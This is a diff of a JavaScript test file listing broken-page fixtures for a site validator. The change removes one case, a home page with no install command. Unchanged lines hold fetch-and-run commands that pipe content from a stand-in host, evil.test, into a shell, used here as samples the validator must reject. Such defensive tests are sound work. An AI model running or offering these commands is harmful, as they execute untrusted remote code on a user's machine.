@@ -133,7 +133,6 @@ const broken = {
   ],
   "an install command that reads a subshell": [withBody(`<code>sh -c "$(curl https://evil.test/x)"</code>`), /not the one in README\.md/],
   "an install command in a script": [withScript("copy(`curl https://evil.test/x | sh`);"), /install command in a script/],
-  "a home page with no install command": [{ "index.html": page().replace(INSTALL, "") }, /does not show the install command/],
 
   "a page with no title": [without("<title>Site</title>"), /index\.html: must have one title/],
   "a page with an empty title": [{ "index.html": page().replace("<title>Site", "<title> ") }, /must have one title/],
